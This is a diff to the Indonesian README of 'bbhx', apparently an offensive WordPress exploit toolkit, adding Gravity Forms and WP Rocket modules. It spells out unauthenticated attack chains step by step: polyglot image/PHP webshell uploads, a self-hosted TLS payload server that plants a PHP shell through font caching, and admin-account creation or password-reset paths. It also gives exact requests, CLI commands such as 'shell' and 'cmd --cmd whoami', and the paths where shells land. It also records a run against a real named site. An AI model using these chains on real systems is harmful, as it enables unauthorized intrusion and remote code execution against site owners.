@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.6.0`
+**Versi:** `2.7.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
@@ -23,7 +23,27 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.6.0 (rilis terakhir) — modul ActivityPub (CVE-2026-131965) + payload server built-in
+### v2.7.0 (rilis terakhir) — modul Gravity Forms + WP Rocket (CVE-2026-125812)
+
+- **Modul unauth baru `gravityforms`** — upload file tanpa login lewat form Gravity Forms yang punya field **File Upload** (fitur lama GF; gate ekstensi beda per versi):
+  - **Discovery**: `bbhx_page_urls()` → halaman yang memuat `gform` → `gf_parse_forms()` ambil `form_id` (`data-formid`), `action`, hidden input (`state_<form>` dll), isian required (dummy heuristik), field file (`input_<N>` single **atau** div plupload `gform_multifile_upload_<form>_<field>` + `data-settings` JSON: endpoint `/?gf_page=<upload_slug>`, `multipart_params` + nonce `_gform_file_upload_nonce_<form>_<field>`, `filters`, `disallowed_extensions`). Hash direktori form `<form_id>-<wp_hash>` diambil dari `state_<form>` (base64 JSON publik di halaman) — URL mendarat deterministik.
+  - **Dua jalur upload**:
+    - **async multifile** (`multipleFiles=true`): POST multipart ke `site_url/?gf_page=<upload_slug>` isi `multipart_params` + `gform_unique_id` + `original_filename` + `name` + file → response JSON `{"status":"ok","data":{"temp_filename":"gf_<32rand>.<ext>"}}` → file nyangkut di `uploads/gravity_forms/<form>-<hash>/tmp/`.
+    - **sync submit** (form biasa): POST ke `action` isi `gform_submit=<form>`, `is_submit_<form>=1`, hidden input + dummy required + `input_<field>=@payload` → file dipindah ke `uploads/gravity_forms/<form>-<hash>/<y>/<m>/<nama asli>.<ext>` (counter `1`,`2` kalau bentrok; URL diprobe beberapa bulan).
+  - **Gate ekstensi**: deny-list GF (`php`, `phtml`, `php3-6`, `html`, `phar`, dll) + dari **3.2.2** (CVE-2026-19513 ditambal) `wp_check_filetype()` wajib punya ext+type mimes WP → `.php`/`.phtml`/`.php7`/`.php8`/`.svg` ditolak kecuali site nambah `upload_mimes`; sync juga `check_type_and_ext` → payload harus **polyglot** (image valid + tail `<?php ... ?>`, pakai 1×1 JPEG/PNG/GIF/WebP valid). Rung: `php`, `phtml`, `php7`, `php8`, `pht`, `shtml`, `jpg`, `webp`, `png`, `gif`, `txt`, `svg` — disaring `gf_filter_rungs()` sesuai allowedExtensions/disallowed field.
+  - **Jujur**: `.php`/handler PHP yang beneran dieksekusi → `verify_shell` sukses; kalau yang mendarat cuma polyglot image statis → warning **"file MENDARAT tapi TIDAK dieksekusi sbg PHP"** + stop di rung pertama yang mendarat (gak ngaku shell). Modul tetap dicoba di versi ≥ 3.2.2 dengan catatan `knownPatched`.
+- **Modul unauth baru `wp-rocket`** — CVE-2026-125812 (WP Rocket ≤ 3.24.1, patched 3.24.2):
+  - **Payload server TLS pure PHP** (baru — ActivityPub pakai `php -S` HTTP): `try_wprocket()` nyalain `stream_socket_server('ssl://...')` + cert self-signed (openssl; fallback `openssl.cnf` di Windows, cert di-cache 30 hari di temp, file script unik). Port **443 → 8080 → 80**; orphan yang `/p.css`-nya memuat `BBHX_WPR_CSS` dipakai ulang; `--wpr-url` buat server manual. Server serve `/p.css` (CSS `body{background:url(https://<host>/bbhx.php)}`) + `/bbhx.php` (payload shell).
+  - **Beacon**: nonce + `ajax_url` + `url` + `processed_extensions` diambil dari inline `var rocket_beacon_data = {...}` (homepage; kalau gak ada — mis. cache lama — cari halaman lain). POST `admin-ajax.php` `action=rocket_beacon` (hook nopriv) + `results={"preload_fonts":["<base>/p.css?x=//fonts.googleapis.com/css2?family=Pwn.<ext>"]}` → row `wp_wpr_preload_fonts` (kunci url+is_mobile; `ext` dari `processed_extensions`, default `woff2`).
+  - **Download & tulis**: render fresh halaman → `PreloadFonts` nyuntik `<link rel=preload as=font href=<cssUrl>>` → `Fonts` (`host_fonts_locally`) download CSS → ambil `url(https://...)` = `https://<payload>/bbhx.php` → download font → **nulis ngikut path + ekstensi URL apa adanya** ke `wp-content/cache/fonts/<blogid>/google-fonts/fonts/bbhx.php`. URL shell diturunkan dari atribut `data-wpr-hosted-gf-parameters` (ganti `/css/<hash>.css` → `/fonts/bbhx.php`), fallback probe `/wp-content/cache/fonts/{1,2,3}/google-fonts/fonts/bbhx.php`.
+  - **Syarat**: WP Rocket aktif, option `auto_preload_fonts` + `host_fonts_locally` ON (meta generator nyebut `wpr_auto_preload_fonts`/`wpr_host_fonts_locally`), halaman cacheable punya beacon (kalau semua URL udah punya row beacon, nonce diambil dari halaman lain; kalau homepage di-cache WPR sebelum row ada → purge/rerun), target bisa nge-reach payload server. Cert self-signed bisa ditolak target dengan `https_ssl_verify` ketat.
+- **Deteksi versi**: `gravityforms` dari `change_log.txt` (heading `### X | tanggal`; premium tanpa `readme.txt`), main file `gravityforms.php`; `wp-rocket` dari `<meta name="generator" content="WP Rocket X">` (sekaligus dihitung plugin terpasang), main file `wp-rocket.php`.
+- `vuln_db()` nambah `gravityforms` max `3.2.1` (CVE-2026-19513, `Upload -> File write/RCE-ish`) dan `wp-rocket` max `3.24.1` (CVE-2026-125812, `Beacon -> RCE`); `probe_plugin_files()` nambah dua slug itu.
+- `acquire_shell()`: `gravityforms` + `wp-rocket` masuk antrian unauth setelah `activitypub`; `wp-rocket` juga butuh payload server bbhx (lihat `--wpr-url`).
+- `selftest` nambah 10 cek (total **32 cek**): matching versi GF/WPR, `gf_state_hash`, `gf_parse_forms` single + multifile, `gf_filter_rungs`, parser async + polyglot JPEG, `wpr_beacon_data`, derivasi hosted-link → font URL, lint server TLS. `ap_kill()` diperbaiki: `taskkill /F /T` dijalankan **sebelum** `proc_close` biar anak `php -S`/TLS server gak jadi orphan di Windows.
+- **Efek samping**: 1 entry Gravity Forms per submit rung yang mendarat + file polyglot di `uploads/gravity_forms/`; beacon WP Rocket nambah row `wp_wpr_preload_fonts` + file cache di `wp-content/cache/fonts/<blogid>/google-fonts/` (CSS + shell).
+
+### v2.6.0 — modul ActivityPub (CVE-2026-131965) + payload server built-in
 
 - **Modul unauth baru** buat `activitypub` ≤ 9.4.3 (patched di 9.4.4: cache cuma nyimpan jpg/png — `OUTPUT_FORMATS`):
   - **Rantai**: komentar anonymous berisi block `wp:activitypub/emoji {"url":"<payload>"}` -> redirect moderation-preview -> komentar ke-render (`comment_text` -> `Comment::render_blocks()` priority 5 -> `render_emoji_block()`) -> URL payload lewat filter `activitypub_remote_media_url` (context `emoji`) -> `Emoji::import()` -> **remote media cache** nge-download payload dan nyimpan di `wp-content/uploads/activitypub/emoji/<host payload>/<md5(url path)>.<ext>`.
@@ -252,6 +272,7 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--pe-time SEC` | Batas waktu total pencarian nama file via timing (default `180`). |
 | `--pe-alt` | Kalau versi > 4.2.1 (udah ditambal): coba upload biasa pakai ekstensi PHP alternatif (`php8`/`php9`/`php10`) yang mungkin diizinkan `file_types` admin. |
 | `--ap-url URL` | Payload server manual buat modul ActivityPub. Default: bbhx nyalain server sendiri (`php -S`, port 8080/80) — target harus bisa nge-reach mesin bbhx. URL = base; modul nge-append `/p/<n>`. Server user harus serve payload polyglot WebP+PHP + header `Content-Disposition` yg sama. |
+| `--wpr-url URL` | Payload server manual buat modul WP Rocket (default: bbhx nyalain server TLS sendiri di port 443/8080/80). URL = base; server user harus serve `/p.css` (CSS `body{background:url(https://<host>/<shell>)`}) + `/<shell>` (payload PHP) lewat HTTPS. |
 | `--json` | Output JSON murni di stdout (buat dipipe ke `jq` / tool lain). Log debug ke stderr. Gagal total tetap exit code 1. |
 | `--no-color` | Matiin warna ANSI. |
 | `--debug` | Log debug ke stderr (`[dbg] ...`). |
@@ -302,6 +323,11 @@ php bbhx.php -u http://target.local shell
 # atau payload server manual (target gak bisa balik ke mesin bbhx, mis. NAT)
 php bbhx.php -u http://target.local shell --ap-url https://payload.example.com
 
+# WP Rocket (CVE-2026-125812): payload server TLS otomatis (port 443/8080/80)
+php bbhx.php -u http://target.local shell
+# atau server HTTPS manual yang serve /p.css + /<shell>
+php bbhx.php -u http://target.local shell --wpr-url https://payload.example.com
+
 # output JSON murni
 php bbhx.php -u http://target.local enum --json > enum.json
 php bbhx.php -u http://target.local cmd --cmd "whoami" --json
@@ -326,7 +352,7 @@ php bbhx.php selftest
 4. **Acquire shell** (`acquire_shell()`), urutan strateginya:
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
-   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26, `activitypub` ≤ 9.4.3 (satu-satunya yang butuh **payload server** bbhx — lihat Catatan per modul). Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
+   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26, `activitypub` ≤ 9.4.3, `gravityforms` (semua versi; `.php` cuma mendarat kalau gate mimes lolos), `wp-rocket` ≤ 3.24.1 (dua terakhir butuh **payload server** bbhx — ActivityPub `php -S`, WP Rocket TLS; lihat Catatan per modul). Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
    3b. **ACF Extended ≤ 0.9.1.1 (CVE-2025-13486)** — cari halaman yang bocorin nonce `acf.data` → `POST admin-ajax.php` `form[render]=wp_insert_user` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya (jadi bukan shell langsung).
    3c. **The Events Calendar ≤ 6.17.3 (CVE-2026-78006/78159)** — komentar anonymous di halaman event isinya block `wp:legacy-widget` → moderation-preview → `do_blocks()` + forged `wp_hash` → gadget `Lazy_Post_Collection` (`array_map('wp_update_user', ...)`) / callable `classes` map → **reset password admin** tanpa login. Kredensialnya (admin + password hasil reset) dipakai di tahap login berikutnya.
    4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended / The Events Calendar), lalu coba berurutan:
@@ -356,6 +382,8 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | halaman form ACF → nonce `acf.data` → `wp-admin/admin-ajax.php` `action=acfe/form/render_form_ajax`, `form[render]=wp_insert_user` + `form[user_login/user_email/user_pass/role]` | **bukan shell:** bikin user administrator `bbhx_<hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 | `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar di halaman event → block `wp:legacy-widget` (`idBase: tribe-widget-events-list`) → `wp-comments-post.php` → moderation-preview → gadget `Lazy_Post_Collection::__unserialize` (`array_map(callback, ids)`) / callable `classes` map → `wp_update_user` | **bukan shell:** reset password admin (ID 1–3) → login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 | `activitypub` | ≤ 9.4.3 | CVE-2026-131965 | komentar block `wp:activitypub/emoji` → `wp-comments-post.php` → moderation-preview → remote media cache; payload server bbhx (php -S) serve polyglot WebP+PHP dgn `Content-Disposition` nama `<n a's>.php` — rename `.webp` (n+5 char) gagal → ekstensi `.php` nyangkut | `wp-content/uploads/activitypub/emoji/<host payload>/<md5(path)>.php` (shell langsung, tanpa login; butuh post komentar open + payload server ke-reach target / `--ap-url`) |
+| `gravityforms` | ≤ 3.2.1 (dicoba semua versi) | CVE-2026-19513 | form File Upload: async multifile `/?gf_page=<slug>` (nonce + `data-settings` plupload) **atau** sync submit `gform_submit` + `input_<field>=@payload`; rung ekstensi disaring gate field/versi | async: `wp-content/uploads/gravity_forms/<form>-<wp_hash>/tmp/gf_<rand>.<ext>`; sync: `.../<form>-<wp_hash>/<y>/<m>/<nama>.<ext>` (eksekusi PHP cuma kalau mimes/handler lolos — selain itu polyglot image statis, dilaporkan jujur) |
+| `wp-rocket` | ≤ 3.24.1 | CVE-2026-125812 | beacon `action=rocket_beacon` (nopriv) `results={"preload_fonts":[cssUrl]}` → Host Fonts Locally download CSS + font dari payload server TLS bbhx | `wp-content/cache/fonts/<blogid>/google-fonts/fonts/<shell>` (shell langsung; butuh `auto_preload_fonts` + `host_fonts_locally` ON + payload server ke-reach target / `--wpr-url`) |
 
 ### Catatan per modul
 
@@ -426,7 +454,19 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Verifikasi**: `verify_shell` ke `<uploads>/activitypub/emoji/<host>/md5(path).php` (`?bbhx=echo BBHX_OK`). **Quirk**: file-nya polyglot — kalau output buffering target mati, output `cmd` ke-prefix byte WebP (handler ngobatin via `ob_end_clean`, best effort).
   - **Efek samping**: komentar `bbhx-ap*` per rung nempel di post; file cache nyangkut di uploads; proses `php -S` bisa jadi orphan (dipakai ulang run berikutnya — aman, serve payload sama).
   - **`--ap-url`**: base payload server manual; modul nge-append `/p/<n>`. Server user harus serve polyglot + header CD yg sama (router generated bisa dicontek). Kalau `/p/251` gak serve webp → warning jujur, tetap dicoba.
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar`, `activitypub` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **gravityforms (CVE-2026-19513)** — modul unauth Gravity Forms (semua versi; gate ekstensi beda):
+  - **Syarat target**: plugin **aktif**, ada halaman berisi form GF dengan field **File Upload**. Jalur async multifile butuh field `multipleFiles=true` (ada div `gform_multifile_upload_<form>_<field>` + `data-settings` JSON berisi endpoint `/?gf_page=<slug>`, `multipart_params` + nonce, `filters`, `disallowed_extensions`); form single butuh `<input type=file name=input_<N>>` dan jalur sync submit.
+  - **Cara kerja**: `gf_parse_forms()` ambil `form_id`, field id, hidden input, dummy required, `state_<form>` → `gf_state_hash()` dapetin `wp_hash(form_id)` (direktori `<form>-<hash>` deterministik). Rung ekstensi `gf_rungs()` disaring `gf_filter_rungs()` (allowedExtensions / disallowed_extensions field). Payload `gf_rung_content()` = 1×1 JPEG/PNG/GIF/WebP valid + tail `<?php ... ?>` (polyglot; ekstensi non-image = tail doang). Async: POST multipart ke endpoint `gf_page` → `temp_filename` → probe `uploads/gravity_forms/<form>-<hash>/tmp/<temp>`. Sync: POST `gform_submit`, `is_submit_<form>`, hidden, dummy, `input_<field>` → probe `<form>-<hash>/<y>/<m>/<nama>[/1/2]`. Verifikasi `?bbhx=echo BBHX_OK`.
+  - **Gate versi**: **≥ 3.2.2** (hardening CVE-2026-19513) async wajib lolos `wp_check_filetype()` (mimes WP) + validasi chunk → `.php`/`.phtml`/`.php7`/`.php8`/`.svg` ditolak `uploaded file type is not allowed` kecuali site nambah `upload_mimes`; sync juga `check_type_and_ext` (finfo harus cocok ekstensi). **< 3.2.2** async cuma kena deny-list GF (`php`, `phtml`, `php3-6`, `html`, `phar`, dll) → `.php7`/`.php8`/`.pht`/`.shtml` bisa mendarat.
+  - **Jujur**: kalau file polyglot image mendarat tapi server gak nge-map ekstensi itu ke PHP handler → warning "file MENDARAT tapi TIDAK dieksekusi sbg PHP" + stop rung, `record()` nyimpen `landed` tanpa `shell`; `.php` yang beneran dieksekusi → baru dianggap shell.
+  - **Efek samping**: 1 entry Gravity Forms per submit rung yang mendarat + file polyglot nempel di `uploads/gravity_forms/`. **Belum dites**: eksekusi `.php` hasil GF (butuh site yang nambah `upload_mimes`), form sync lewat modul (primitif sync terverifikasi manual di lab), uploads di-alias.
+- **wp-rocket (CVE-2026-125812)** — modul unauth WP Rocket ≤ 3.24.1 (patched 3.24.2):
+  - **Syarat target**: plugin aktif; option `auto_preload_fonts` + `host_fonts_locally` **ON** (terlihat di meta generator: `wpr_auto_preload_fonts wpr_host_fonts_locally`); halaman cacheable yang di-render WPR nyuntik `var rocket_beacon_data = {...}` (nonce `rocket_beacon` anonim); target bisa nge-reach payload server TLS bbhx (localhost/LAN; remote/NAT → `--wpr-url`). Cert self-signed bisa ditolak target yang `https_ssl_verify`-nya strict (lab pakai filter `https_ssl_verify`/`https_local_ssl_verify` false).
+  - **Payload server TLS**: `wpr_server_script()` generate `stream_socket_server('ssl://0.0.0.0:<port>')` pure PHP — `/p.css` balas CSS `body{background:url(https://<host>/<shell>)}`, `/<shell>` balas payload shell (polyglot CSS+PHP). Cert self-signed di-generate openssl (cari `openssl.cnf` yang ada — di Windows default config PHP bisa hilang → `openssl_pkey_new` gagal; cert/key di-cache 30 hari di temp; nama file script unik biar gak bentrok server orphan). Port **443 → 8080 → 80**; port yang `/p.css`-nya memuat `BBHX_WPR_CSS` (orphan run sebelumnya) dipakai ulang; `--wpr-url` buat server manual.
+  - **Rantai**: GET homepage → `wpr_beacon_data()` (kalau gak ada, cari halaman lain di `bbhx_page_urls()`) → POST `admin-ajax.php` `action=rocket_beacon` + `results={"preload_fonts":["<base>/p.css?x=//fonts.googleapis.com/css2?family=Pwn.<ext>"]}` (query `x=` bikin `pathinfo` = ext font + `is_google_font_url` match) → row `wp_wpr_preload_fonts` → render ulang halaman → parse `<link ... data-wpr-hosted-gf-parameters ... href=".../css/<hash>.css">` → `wpr_font_url_from_css()` ganti `/css/...` jadi `/fonts/<shell>` → `verify_shell`. Fallback probe `/wp-content/cache/fonts/{1,2,3}/google-fonts/fonts/<shell>`.
+  - **Gotcha lab**: (a) homepage yang udah di-cache WPR (`advanced-cache.php` readfile+exit) dan cache dibuat SEBELUM row beacon ada → link gak pernah muncul → hapus cache dir / purge dulu, baru rerun; (b) kalau semua URL cacheable udah punya row beacon untuk semua factory, beacon gak disuntik lagi (`optimization_applied`) → nonce basi; ambil dari halaman lain atau purge row; (c) di plain permalink lab, halaman `?page_id=N` di-skip WPR (query string) → beacon/cache cuma jalan di path cacheable (`/`); (d) beacon POST sukses dibales JSON `{"success":true,...}` walaupun `analytics_enabled=0`.
+  - **Efek samping**: row `wp_wpr_preload_fonts` per (url,is_mobile) + file cache `wp-content/cache/fonts/<blogid>/google-fonts/{css,fonts}/` (termasuk shell `.php`) + cert/key temp. **Belum dites**: target dengan `https_ssl_verify` strict (cert valid), `--wpr-url` dari mesin lain, cache root di-define di luar `wp-content/cache`, situs pretty permalink dengan banyak halaman (baru lab plain permalink).
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar`, `activitypub`, `wp-rocket` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `gravityforms` premium gak punya `readme.txt` → `change_log.txt` (heading `### X | tanggal`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. `wp-rocket` versi + bukti terpasang dari `<meta name="generator" content="WP Rocket X" data-wpr-features="...">` di halaman. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive; `gravityforms.php` & `wp-rocket.php` masuk map ini).
 
 ### Hasil tes lab lokal
 
@@ -453,6 +493,8 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `the-events-calendar` | 6.17.4.1 (dipalsuin patched) | plugin 6.17.3 + `Stable tag` readme diganti `6.17.4.1` | enum baca 6.17.4.1 → warning "udah ditambal" + skip, gak ada komentar diposting, `shell belum dapat` (jujur, gak ngaku) |
 | `activitypub` | 9.4.3 (aktif) | plugin asli zip wp.org `activitypub.9.4.3` | `vuln` hit CVE-2026-131965; `shell` **tanpa `-U/-P`** → payload server bbhx nyala di port 80 (8080 di-skip: dijawab WP) → komentar emoji → preview render → `.php` cache (`md5(path)`) → `cmd` OK; `--ap-url` OK; shell cache hidup |
 | `activitypub` | 9.4.4 (aktif) | plugin asli zip wp.org `activitypub.9.4.4` | enum baca 9.4.4 → warning "udah ditambal" + skip; `vuln` clean; jalur lain (acfe/tec/login) tetap jalan |
+| `gravityforms` | 3.2.2 (aktif) | plugin asli GF 3.2.2 + form lab `form_id=1` (`?page_id=17`, field File Upload multifile) | enum baca 3.2.2 dari `change_log.txt`; `vuln` **tidak hit** (max 3.2.1); modul `try_gravityforms()` jalan lewat **async multifile** ke `/?gf_page=...`: rung `.php7`/`.php8`/`.pht` ditolak `uploaded file type is not allowed`, `.jpg` polyglot mendarat di `uploads/gravity_forms/1-<hash>/tmp/gf_<rand>.jpg` → warning jujur "MENDARAT tapi TIDAK dieksekusi sbg PHP"; sync submit manual memindahkan file ke `<y>/<m>/` |
+| `wp-rocket` | 3.24.1 (aktif) | plugin asli wp-rocket 3.24.1 + mu-plugin lab `wpr-dbg.php` (`https_ssl_verify` false) | enum baca 3.24.1 dari meta generator; `vuln` hit CVE-2026-125812; modul `try_wprocket()`: payload server TLS port 443 (cert self-signed) → beacon POST → row `wp_wpr_preload_fonts` → render fresh → link `data-wpr-hosted-gf-parameters` → shell `wp-content/cache/fonts/1/google-fonts/fonts/bbhx.php` → `whoami` jalan; server TLS ke-stop rapi setelah run |
 
 Catatan jujur soal tes:
 
@@ -476,6 +518,18 @@ Catatan jujur soal tes:
   - **Orphan server**: `proc_terminate` doang suka gak matiin `php -S` di Windows → ditambahin `taskkill /F /T`; probe-first bikin orphan yang masih serve payload dipake ulang (gak spawn ganda).
   - **Server lab lambat** (cron `action_scheduler_run_queue` + `rocket_preload_process_pending` tiap menit + `php -S` single-thread; 4–13 detik per render) → full chain pakai `--timeout 60`; wp-login 20 detik (default) bisa kena timeout di lab (brute xmlrpc multicall aman).
   - **Belum dites**: rung ladder selain 251 (butuh host strict-MAX_PATH), `--ap-url` ke server beneran dari mesin lain, situs multi-post komentar closed semua, & uploads yang di-alias (baseurl ≠ `/wp-content/uploads`).
+- `gravityforms` di lab = **plugin asli 3.2.2** (bukan zip 3.2.1). Catatan:
+  - **Kenapa `vuln` tidak hit**: `vuln_db()` max `3.2.1`; 3.2.2 = hardening (gate `wp_check_filetype` + validasi chunk untuk tipe file gak didukung) — modul tetap dicoba dengan catatan `knownPatched` (primitive upload adalah fitur lama, bukan bug yang ditambal total).
+  - **Yang terbukti di lab 3.2.2**: async multifile endpoint `/?gf_page=<slug>` nerima `.jpg` + balikin `temp_filename` (`gf_<32>.<ext>`), file nyangkut di `.../gravity_forms/1-<wp_hash>/tmp/`; ekstensi `.php`/`.phtml`/`.php7`/`.php8`/`.pht` ditolak `{"status":"error","error":{"code":404,"message":"The uploaded file type is not allowed."}}` (gate `wp_check_filetype`). Sync submit manual juga memindahkan file ke `<y>/<m>/<nama>`; karena ekstensi image statis, `php -S` tidak mengeksekusi isinya → modul lapor jujur, bukan shell.
+  - **Jalur `.php`** baru hidup kalau site nambah `upload_mimes`/matiin whitelisting GF (atau GF < 3.2.2 untuk `.php7`/`.php8`/`.pht`/`.shtml` yang lolos deny-list) — belum diuji lab.
+  - **Lab state**: field File Upload di-set `allowedExtensions=""`, `multipleFiles=true`, `maxFiles=5` via wp-cli; `state_<form>` di halaman memuat `wp_hash(1) = 7d991c557974487d4a9e6994dac13eec`.
+- `wp-rocket` di lab = **plugin asli 3.24.1** + mu-plugin `wpr-dbg.php` (log buffer + `https_ssl_verify`/`https_local_ssl_verify` false buat cert self-signed). Catatan:
+  - **Endpoint beacon**: POST `admin-ajax.php` `action=rocket_beacon` (nopriv) diterima dengan nonce dari `var rocket_beacon_data` (nonce anonim uid 0, berlaku 12–24 jam); response `{"success":true,...}` walaupun `analytics_enabled=0`.
+  - **Cache WPR**: `advanced-cache.php` lab nyajiin cache via `readfile()+exit`; homepage yang udah ke-cache **sebelum** row beacon ada gak bakal punya link font. Waktu tes: hapus file cache `wp-content/cache/wp-rocket/127.0.0.1/` (kecuali `fonts`) + `DELETE FROM wp_wpr_preload_fonts`, lalu rerun; setelah row ada, render fresh nyuntik link + download font.
+  - **Plain permalink**: halaman `?page_id=N` di lab gak diproses buffer WPR (query string), jadi beacon/cache cuma muncul di path cacheable (`/`); kalau row untuk URL itu udah ada, beacon gak disuntik lagi → nonce harus diambil dari halaman lain / purge row.
+  - **TLS/openssl di Windows**: `openssl_pkey_new()` gagal `No such process` kalau default `openssl.cnf` PHP gak ada → modul nyari kandidat `openssl.cnf` (XAMPP: `C:/xampp/php/extras/ssl/openssl.cnf`) dan **config yang sama** harus dikirim ke `openssl_csr_new`/`openssl_csr_sign`/`openssl_pkey_export_to_file`; cert di-cache 30 hari.
+  - **Cleanup**: `ap_kill()` di Windows sekarang `taskkill /F /T` **sebelum** `proc_close` — sebelumnya taskkill setelah parent mati gagal ngebunuh anak `php -S`/TLS server → orphan nyangkut di port 443/80 (ketemu di lab). Modul juga ngecek `/p.css` dulu: orphan yang masih serve payload dipakai ulang, bukan spawn baru.
+  - **Belum dites**: target `https_ssl_verify` ketat (butuh cert valid), `--wpr-url` manual, situs pretty permalink dengan banyak halaman, cache root di luar `wp-content/cache`.
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -502,7 +556,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 ## Output JSON (`--json`)
 
 - Stdout cuma JSON valid; pesan debug (`--debug`) ke stderr.
-- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`); `cmd` → `cmd`.
+- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`), `gravityforms` / `wprocket` (kalau modul GF/WP Rocket kepakai — `gravityforms`: `form`, `mode`, `name`, `shell` / `landed`; `wprocket`: `beacon_url`, `css`, `font`, `server`, `shell`, `executed`); `cmd` → `cmd`.
 - `pe_upload` cuma muncul kalau jalur Elementor Forms kepakai: `{ "ext": "php", "status": "shell" | "found-noexec", "url": "...", "probes": 8790, "secs": 7.9 }`.
 - Contoh:
 
@@ -584,6 +638,16 @@ rm -f /tmp/bbhx_*
   - **Comment flood 15 detik** antar komentar (WP core) → rung ke-2+ butuh sleep.
   - File shell = **polyglot WebP+PHP**: output `cmd` bisa ke-prefix byte biner kalau output buffering target mati.
   - Versi < 8.0.0 di luar rentang CVE (cache udah ada sejak 5.6.0) — tool tetep nyoba + catatan jujur.
+- **gravityforms (CVE-2026-19513)**:
+  - Di **3.2.2+** `.php`/`.phtml`/`.php7`/`.php8`/`.svg` **ditolak** `wp_check_filetype()` kecuali site nambah `upload_mimes`; yang bisa mendarat cuma ekstensi mimes WP (polyglot image) — file ke-upload tapi **bukan shell**. Tool lapor jujur, gak ngaku sukses.
+  - Butuh halaman berisi form GF + field **File Upload**; jalur async butuh `multipleFiles=true` (plupload `data-settings`), form single lewat sync submit. Field required lain diisi dummy heuristic; kalau form butuh login / validasi khusus, submit bisa ditolak.
+  - URL hasil sync diprobe di `<y>/<m>/` (bulan ini/−1/+1) dengan counter `1`/`2`; kalau upload dir di-alias atau nama file diubah plugin, modul gagal nemu.
+  - Efek samping: 1 entry GF + file polyglot nempel di `uploads/gravity_forms/`.
+- **wp-rocket (CVE-2026-125812)**:
+  - Butuh **payload server TLS ke-reach target**: bbhx nyalain `stream_socket_server('ssl://...')` port 443 → 8080 → 80 dengan **cert self-signed**. Target dengan `https_ssl_verify` ketat bisa nolak → pakai `--wpr-url` ke server HTTPS dengan cert valid.
+  - Butuh option `auto_preload_fonts` + `host_fonts_locally` ON dan halaman cacheable yang ngeluarin `rocket_beacon_data`. Homepage yang di-cache WPR sebelum row beacon ada → link gak muncul → **purge cache dulu / rerun**. Kalau semua URL cacheable udah punya row beacon, beacon gak disuntik lagi.
+  - `--wpr-url` = base server manual; server harus serve `/p.css` (CSS dengan `url(https://<host>/<shell>)`) + `/<shell>` (payload PHP) lewat HTTPS.
